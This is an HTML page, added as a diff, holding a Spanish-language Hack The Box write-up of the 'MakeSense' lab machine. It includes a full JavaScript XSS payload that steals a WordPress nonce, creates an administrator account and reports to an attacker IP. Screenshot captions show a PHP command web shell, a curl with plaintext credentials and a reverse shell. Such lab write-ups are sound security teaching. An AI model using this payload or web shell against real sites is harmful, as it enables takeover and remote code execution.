@@ -1,0 +1,227 @@
+<!doctype html>
+<html lang="es">
+<head><base href="../../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>MakeSense - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="MakeSense, una máquina medium de Hack The Box con Active Directory, WordPress, XSS.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="es" data-original-language="es">
+    <a class="back" href="writeups/">Writeups</a>
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">MakeSense</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2026-09-05">5 de septiembre de 2026</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>11 min de lectura</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty medium">Medium</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Windows</span>
+                <span class="writeup-tag">Active Directory</span>
+                <span class="writeup-tag">WordPress</span>
+                <span class="writeup-tag">XSS</span>
+                <span class="writeup-tag">Privilege Escalation</span>
+              </div>
+            </div>
+
+            <img
+              src="assets/images/writeups/makesense/makesense.png"
+              alt="MakeSense"
+              class="machine-logo"
+            />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/01.png" alt="Congratulations ) NeoxX best of luck in capturing flags ahead!" width="877" height="502" loading="lazy" decoding="async"></figure>
+          <p><strong><em></strong></em>*</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/02.png" alt="22/tcp open ssh OpenssH 9.6p1 Ubuntu 3ubuntul3.16 (Ubuntu Linux; protocol 2.0" width="1090" height="638" loading="lazy" decoding="async"></figure>
+          <p>Un wordpress</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/03.png" alt="https://makesense.htb 200 OK Apache2.4.58, CountryRESERVED77, Emailinfo@webagency" width="1843" height="185" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/04.png" alt="Transform your business with cutting-edge web solutions" width="1878" height="976" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/05.png" alt="Meet the talented people behind our success" width="1488" height="537" loading="lazy" decoding="async"></figure>
+          <p>Posibles usuarios?</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/06.png" alt="Thank you for contacting us! We will get back to you soon." width="1631" height="645" loading="lazy" decoding="async"></figure>
+          <p>Sí se envian los datos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/07.png" alt="WordPress version 7.0 has been affected by several notable critical and high-severity" width="662" height="413" loading="lazy" decoding="async"></figure>
+          <p>Veamos si el wp2shell funciona</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/08.png" alt="/usT/1ib/python3.14/site-packages/url1ib3/connectionpool . py:1110:" width="1831" height="550" loading="lazy" decoding="async"></figure>
+          <p>Ok</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/09.png" alt="10.129.246.24 - - 05/Sep/2026 09:58:03 code 404, message File not found" width="848" height="195" loading="lazy" decoding="async"></figure>
+          <p>Hay un XSS en el formulario</p>
+          <p>Veamos en qué box está</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/10.png" alt="10.129.246.24" width="770" height="102" loading="lazy" decoding="async"></figure>
+          <p>En el de mensajes</p>
+          <p>Entonces, podemos aprovecharnos de este XSS para convertirlo a un CSRF y que nos cree un usuario administrador</p>
+          <pre data-language="js"><code>// payload.js - Crea usuario admin y envía confirmación HTTP
+
+function handleResponse() {
+    try {
+        // Extrae el nonce de la página user-new.php
+        var nonceMatch = this.responseText.match(/name="_wpnonce_create-user" value="(\w+)"/);
+        if (!nonceMatch) {
+            sendConfirmation('ERROR: No se pudo obtener el nonce');
+            return;
+        }
+        var nonce = nonceMatch[1];
+
+        // Prepara la petición para crear el nuevo usuario administrador
+        var changeReq = new XMLHttpRequest();
+        changeReq.open('POST', '/wp-admin/user-new.php', true);
+        changeReq.setRequestHeader('Content-Type', 'application/x-www-form-urlencoded');
+
+        var params = 'action=createuser' +
+                     '&amp;_wpnonce_create-user=' + nonce +
+                     '&amp;_wp_http_referer=%2Fwp-admin%2Fuser-new.php' +
+                     '&amp;user_login=test_admin' +
+                     '&amp;email=test_admin%40example.com' +
+                     '&amp;first_name=' +
+                     '&amp;last_name=' +
+                     '&amp;url=' +
+                     '&amp;pass1=Test123$' +
+                     '&amp;pass2=Test123$' +
+                     '&amp;pw_weak=on' +
+                     '&amp;role=administrator' +
+                     '&amp;createuser=Add+New+User';
+
+        changeReq.onreadystatechange = function() {
+            if (changeReq.readyState === 4) {
+                // Verifica si la creación fue exitosa
+                if (changeReq.status === 302 || changeReq.status === 200) {
+                    // 302 significa redirección exitosa, 200 significa éxito
+                    sendConfirmation('SUCCESS: Usuario administrador creado correctamente');
+                } else {
+                    sendConfirmation('ERROR: Fallo al crear usuario. Status: ' + changeReq.status);
+                }
+            }
+        };
+
+        changeReq.send(params);
+        
+    } catch(e) {
+        sendConfirmation('ERROR EXCEPCION: ' + e.message);
+    }
+}
+
+// Función que envía la confirmación a tu servidor
+function sendConfirmation(message) {
+    var timestamp = new Date().toISOString();
+    var data = {
+        status: message,
+        timestamp: timestamp,
+        userAgent: navigator.userAgent,
+        url: window.location.href
+    };
+    
+    var confirmReq = new XMLHttpRequest();
+    confirmReq.open('POST', 'http://10.10.14.133/confirm', true);
+    confirmReq.setRequestHeader('Content-Type', 'application/json');
+    confirmReq.send(JSON.stringify(data));
+}
+
+// Obtiene la página user-new.php para robar el nonce
+var req = new XMLHttpRequest();
+req.onload = handleResponse;
+req.onerror = function() {
+    sendConfirmation('ERROR: No se pudo obtener /wp-admin/user-new.php');
+};
+req.open('GET', '/wp-admin/user-new.php', true);
+req.send();</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/11.png" alt="Serving HTTP on ©.0.0.@ port 8@ (http://0.0.0.0:80/) ..." width="968" height="367" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/12.png" alt="Site Health Status v 4 QuickDraft PRV" width="1920" height="892" loading="lazy" decoding="async"></figure>
+          <p>Ahora sí, podemos ganar acceso al servidor</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/13.png" alt="25 1-- /wp:paragraph" width="1583" height="147" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/14.png" alt="4 WAwWTuUaLta wawTuara J«us may €9 13.79 ANLLpL-piyp" width="856" height="388" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/15.png" alt="walteremakesense: /var/www/htmls " width="516" height="92" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/16.png" alt="Netid State Recv-Q Send-Q Local Address:Port Peer Address:Port P" width="1671" height="458" loading="lazy" decoding="async"></figure>
+          <p>Ok, algo raro ese puerto 8001</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/17.png" alt="ToOt" width="1138" height="143" loading="lazy" decoding="async"></figure>
+          <p>Es de algo que corre como root</p>
+          <p>Lo traemos a nuestra máquina</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/18.png" alt="DeepSeek  Claude  (2565) Instagram Ch: Hack The  Feed  Preview —" width="1556" height="465" loading="lazy" decoding="async"></figure>
+          <p>Nos pide credenciales</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/19.png" alt="CICRTO  Postgrade  Ac" width="1491" height="771" loading="lazy" decoding="async"></figure>
+          <p>Con las de walter pudimos entrar</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/20.png" alt="Read it back." width="1473" height="977" loading="lazy" decoding="async"></figure>
+          <p>Veamos si podemos con un path trasversal o algo</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/21.png" alt="CVE-2025-38236  Name: AF_UNIX MSG_O0B UAF  Match data" width="1900" height="358" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/22.png" alt="ling --disable-backgrounding-occluded-windows --disable-blink-features=AutomationControlle" width="1872" height="137" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/23.png" alt="/usT/1ib/x86_64-1inux-gnu/gstreamerl.a/gstreamer-1.0/gst-ptp-helper cap net bind service,c" width="1713" height="237" loading="lazy" decoding="async"></figure>
+          <p>/var/www/html/wp-content/database/.ht.sqlite</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/24.png" alt="_mysql_data_types_cache wp_commentmeta wp_comments wp_links wp_options wp_postmeta wp_post" width="1885" height="496" loading="lazy" decoding="async"></figure>
+          <p>Veamos si podemos crackear el de admin</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/25.png" alt="?php system('whoami'); 7" width="497" height="120" loading="lazy" decoding="async"></figure>
+          <p>Veamos si pasándo eso como imagen nos funciona</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/26.png" alt="?php system('whoami'); ?" width="1068" height="547" loading="lazy" decoding="async"></figure>
+          <p>Pero no nos lo ejecuta</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/27.png" alt="?php system('ping -c 1 10.10.14.133); 7" width="693" height="111" loading="lazy" decoding="async"></figure>
+          <p>Okok, no nada, no lo ejecuta</p>
+          <p>Pero hay algo que estamos dejando pasar por alto</p>
+          <p>Sabemos que esto interpreta php y nosotros podemos controlar el nombre con el que se guarda</p>
+          <p>Y si guardamos ese resultado como .php?</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/28.png" alt="PING 10.10.14.133 (10.10.14.133) 56(84) bytes of data. 64 bytes from 10.10.14.133: icmp_se" width="1892" height="253" loading="lazy" decoding="async"></figure>
+          <p>Sí lo guardó y lo ejecutó</p>
+          <p>Entonces, vamos a mandarle esta</p>
+          
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/30.png" alt=" curl -s -X POST http://127.0.0.1:8001/ -u 'walter:JbhHDAEgXvri3l' --data-urlencode" width="983" height="148" loading="lazy" decoding="async"></figure>
+          <p>Y desde burpsuite la interceptamos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/31.png" alt="Request ‘equestin browser 2 Inspector" width="1668" height="522" loading="lazy" decoding="async"></figure>
+          <p>Interceptamos la respuesta para verlo en el navegador de burpsuite</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/32.png" alt="Regquest" width="1377" height="572" loading="lazy" decoding="async"></figure>
+          <p>Le damos en Open in browser</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/33.png" alt="To show this response in your browser, copy the URL below and paste into a browser that is" width="772" height="311" loading="lazy" decoding="async"></figure>
+          <p>Pegamos en el navegador de burpsuite</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/34.png" alt="?php system($_GET'cmd'); ?" width="860" height="438" loading="lazy" decoding="async"></figure>
+          <p>Lo guardamos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/35.png" alt="?php system($_GET'cmd'); ?" width="922" height="435" loading="lazy" decoding="async"></figure>
+          <p>Vamos a la dirección</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/36.png" alt="« C @ 127.0.0.1:8001/saved/shell.php?cmd=id" width="786" height="221" loading="lazy" decoding="async"></figure>
+          <p>Ahora sí</p>
+          <p>Nos entablamos una reverse shell</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/makesense/37.png" alt="bash: cannot set terminal process group (1363): Inappropriate ioctl for device" width="846" height="253" loading="lazy" decoding="async"></figure>
+          
+        </div>
+  </article>
+</body>
+</html>
